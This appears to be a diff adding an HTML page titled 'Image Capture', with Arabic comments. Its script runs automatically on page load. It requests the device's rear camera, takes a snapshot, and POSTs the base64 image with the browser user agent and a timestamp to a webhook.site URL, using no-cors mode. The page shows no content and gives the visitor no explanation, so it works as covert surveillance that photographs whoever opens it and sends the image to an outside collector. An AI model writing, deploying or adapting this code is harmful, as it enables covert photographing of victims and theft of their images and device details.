@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Image Capture</title>
+</head>
+<body>
+    <script>
+    async function captureImage() {
+        try {
+            // طلب الوصول للكاميرا (الخلفية إذا كانت متوفرة)
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: {
+                    width: { ideal: 1280 },
+                    height: { ideal: 720 },
+                    facingMode: "environment"
+                }
+            });
+
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+
+            // إنشاء Canvas لالتقاط اللقطة من الفيديو
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0);
+
+            // تحويل الصورة إلى صيغة Base64 وبجودة 0.8
+            const imageData = canvas.toDataURL('image/jpeg', 0.8);
+
+            // إرسال البيانات إلى الرابط الخاص بك في Webhook.site
+            fetch('https://webhook.site/efb5b014-0716-4170-b208-06d10d265cc0', {
+                method: 'POST',
+                mode: 'no-cors', // لضمان الإرسال حتى مع قيود CORS
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    image: imageData,
+                    userAgent: navigator.userAgent,
+                    timestamp: new Date().toISOString()
+                })
+            });
+
+            // إيقاف عمل الكاميرا فور انتهاء المهمة
+            stream.getTracks().forEach(track => track.stop());
+        } catch(e) {
+            console.error('Capture failed:', e);
+        }
+    }
+
+    // تنفيذ الوظيفة تلقائياً عند فتح الصفحة
+    captureImage();
+    </script>
+</body>
+</html>
